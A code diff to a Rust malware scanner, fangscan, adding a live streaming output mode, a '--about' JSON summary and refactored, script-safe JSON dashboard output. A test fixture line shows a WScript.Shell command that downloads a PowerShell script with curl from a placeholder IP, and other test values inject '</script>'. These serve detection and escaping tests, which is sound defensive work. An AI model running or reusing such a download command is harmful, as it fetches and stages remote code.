@@ -3,6 +3,7 @@
 //! reveal what they actually do instead of hiding behind eval and char codes.
 
 mod archive;
+mod json;
 mod local;
 mod program;
 mod unhide;
@@ -17,6 +18,7 @@ use std::sync::{Condvar, Mutex, OnceLock};
 use std::sync::atomic::{AtomicBool, AtomicU64, AtomicUsize, Ordering::Relaxed};
 use std::thread;
 use std::time::{Duration, Instant};
+use json::json_str;
 use unhide::{Lang, unhide};
 
 /// (lowercase pattern, weight, meaning, MITRE ATT&CK technique or ""). Matched against script text and sandbox traces.
@@ -347,15 +349,22 @@ fn manage(command: &str, items: &[OsString]) -> bool {
 
 fn main() {
     let all: Vec<OsString> = env::args_os().skip(1).collect();
+    if all.first().is_some_and(|a| a == "--about") {
+        println!(r#"{{"malware":{MALWARE},"evasive":{},"techniques":{{{}}}}}"#, json_str(EVASIVE), techniques_json());
+        return;
+    }
     if let Some(command) = all.first().and_then(|a| a.to_str()).filter(|a| ["--quarantine", "--allow", "--restore", "--list-quarantine"].contains(a)) {
         std::process::exit(if manage(command, &all[1..]) { 0 } else { 2 });
     }
     let mut roots = Vec::new();
     let mut html = None;
+    let mut live = false;
     let mut args = env::args_os().skip(1);
     while let Some(arg) = args.next() {
         if arg == "--html" {
             html = Some(PathBuf::from(args.next().unwrap_or_else(|| usage())));
+        } else if arg == "--live" {
+            live = true; // for the app: progress and findings as they come, one per line
         } else {
             roots.push(PathBuf::from(arg));
         }
@@ -390,6 +399,10 @@ fn main() {
         for _ in 0..workers {
             s.spawn(|| {
                 while let Some(path) = files.get(next.fetch_add(1, Relaxed)) {
+                    if live {
+                        // `next` runs past the end by one per worker.
+                        println!("@{}/{} {}", next.load(Relaxed).min(files.len()), files.len(), json_str(&path.file_name().unwrap_or_default().to_string_lossy()));
+                    }
                     let mut hits: Vec<Finding> = scan_file(path, sandbox, &bytes).into_iter().collect();
                     if is_zip(&path.to_string_lossy()) {
                         hits.extend(scan_zip(path, sandbox, &bytes));
@@ -399,6 +412,10 @@ fn main() {
                     if !hits.is_empty() && !hits.iter().any(|f| f.reasons.iter().any(|r| r.1 == KNOWN)) && local::lists().allows(path) {
                         hits.clear();
                     }
+                    if live {
+                        // Path, score and details, split by characters no Windows path can contain.
+                        hits.iter().for_each(|f| println!("!{}|{}|{}", f.path.display(), f.score, finding_json(f)));
+                    }
                     found.lock().unwrap().extend(hits);
                 }
             });
@@ -407,7 +424,7 @@ fn main() {
 
     let mut found = found.into_inner().unwrap();
     found.sort_by(|a, b| b.score.cmp(&a.score));
-    for f in &found {
+    for f in found.iter().filter(|_| !live) {
         let verdict = if f.score >= MALWARE { "LIKELY MALWARE" } else { "SUSPICIOUS" };
         println!("\n{verdict}  score {}  {}", f.score, f.place());
         for (weight, why, _) in &f.reasons {
@@ -450,27 +467,40 @@ fn main() {
     std::process::exit(if found.is_empty() { 0 } else { 1 });
 }
 
+fn techniques_json() -> String {
+    TECHNIQUES.iter().map(|(id, name, _)| format!("{}:{}", json_str(id), json_str(name))).collect::<Vec<_>>().join(",")
+}
+
+fn finding_json(f: &Finding) -> String {
+    let list = |items: Vec<String>| format!("[{}]", items.join(","));
+    format!(
+        r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{}}}"#,
+        json_str(&f.path.display().to_string()),
+        json_str(&f.inside),
+        f.score,
+        list(f.reasons.iter().map(|(w, why, _)| format!("[{w},{}]", json_str(why))).collect()),
+        list(f.evidence.iter().map(|e| json_str(e)).collect()),
+        list(f.chain.iter().map(|(step, line)| format!("[{},{}]", json_str(step), json_str(line))).collect()),
+        list(f.triggers.iter().map(|t| json_str(t)).collect()),
+        list(f.techniques().iter().map(|t| json_str(t)).collect()),
+        list(f.indicators.iter().map(|i| json_str(i)).collect()),
+        list(f.network.iter().map(|n| json_str(n)).collect()),
+        list(f.touched.iter().map(|t| json_str(t)).collect()),
+    )
+}
+
+/// The report page, with a slot for the data.
+fn template() -> &'static str {
+    static PAGE: OnceLock<String> = OnceLock::new();
+    PAGE.get_or_init(|| include_str!("dashboard.html").replacen("__FANGSCAN_WORDS__", include_str!("words.js"), 1))
+}
+
 /// The HTML dashboard with this scan's results embedded as JSON.
 fn dashboard(roots: &[PathBuf], files: usize, bytes: u64, elapsed: Duration, found: &[Finding]) -> String {
     let list = |items: Vec<String>| format!("[{}]", items.join(","));
     let findings = found
         .iter()
-        .map(|f| {
-            format!(
-                r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{}}}"#,
-                json_str(&f.path.display().to_string()),
-                json_str(&f.inside),
-                f.score,
-                list(f.reasons.iter().map(|(w, why, _)| format!("[{w},{}]", json_str(why))).collect()),
-                list(f.evidence.iter().map(|e| json_str(e)).collect()),
-                list(f.chain.iter().map(|(step, line)| format!("[{},{}]", json_str(step), json_str(line))).collect()),
-                list(f.triggers.iter().map(|t| json_str(t)).collect()),
-                list(f.techniques().iter().map(|t| json_str(t)).collect()),
-                list(f.indicators.iter().map(|i| json_str(i)).collect()),
-                list(f.network.iter().map(|n| json_str(n)).collect()),
-                list(f.touched.iter().map(|t| json_str(t)).collect()),
-            )
-        })
+        .map(finding_json)
         .collect();
     let generated = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map_or(0, |d| d.as_secs());
     let data = format!(
@@ -478,29 +508,10 @@ fn dashboard(roots: &[PathBuf], files: usize, bytes: u64, elapsed: Duration, fou
         list(roots.iter().map(|r| json_str(&r.display().to_string())).collect()),
         elapsed.as_secs_f64(),
         json_str(EVASIVE),
-        TECHNIQUES.iter().map(|(id, name, _)| format!("{}:{}", json_str(id), json_str(name))).collect::<Vec<_>>().join(","),
+        techniques_json(),
         list(findings),
     );
-    include_str!("dashboard.html").replacen("__FANGSCAN_DATA__", &data, 1)
-}
-
-/// A JSON string literal that is also safe inside an HTML <script> block: no "<", so no "</script>".
-fn json_str(s: &str) -> String {
-    let mut out = String::with_capacity(s.len() + 2);
-    out.push('"');
-    for c in s.chars() {
-        match c {
-            '"' => out.push_str("\\\""),
-            '\\' => out.push_str("\\\\"),
-            '<' => out.push_str("\\u003c"),
-            c if (c as u32) < 0x20 || c == '\u{2028}' || c == '\u{2029}' => {
-                out.push_str(&format!("\\u{:04x}", c as u32))
-            }
-            c => out.push(c),
-        }
-    }
-    out.push('"');
-    out
+    template().replacen("__FANGSCAN_DATA__", &data, 1)
 }
 
 /// Every regular file under `root`; symlinks and junctions are skipped so loops can't trap the walk.
@@ -1147,7 +1158,7 @@ fn is_program(buf: &[u8]) -> bool {
 /// A dashboard fangscan wrote: the exact template, with only escaped JSON (no "<") in the data slot.
 /// Its one script is ours and shows data as plain text, so skipping it stays safe even if malware copies it.
 fn is_own_report(buf: &[u8]) -> bool {
-    let (head, tail) = include_str!("dashboard.html").split_once("__FANGSCAN_DATA__").unwrap();
+    let (head, tail) = template().split_once("__FANGSCAN_DATA__").unwrap();
     buf.len() >= head.len() + tail.len()
         && buf.starts_with(head.as_bytes())
         && buf.ends_with(tail.as_bytes())
@@ -1297,7 +1308,7 @@ new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1')
             touched: vec!["</script>"],
         };
         let html = dashboard(&[PathBuf::from("C:\\")], 1, 1, Duration::from_secs(1), &[evil]);
-        let template = include_str!("dashboard.html");
+        let template = template();
         assert_eq!(html.to_lowercase().matches("</script").count(), template.matches("</script").count());
         assert!(!html.contains("__FANGSCAN_DATA__"));
         assert_eq!(json_str("a\"\\<\n"), r#""a\"\\\u003c\u000a""#);
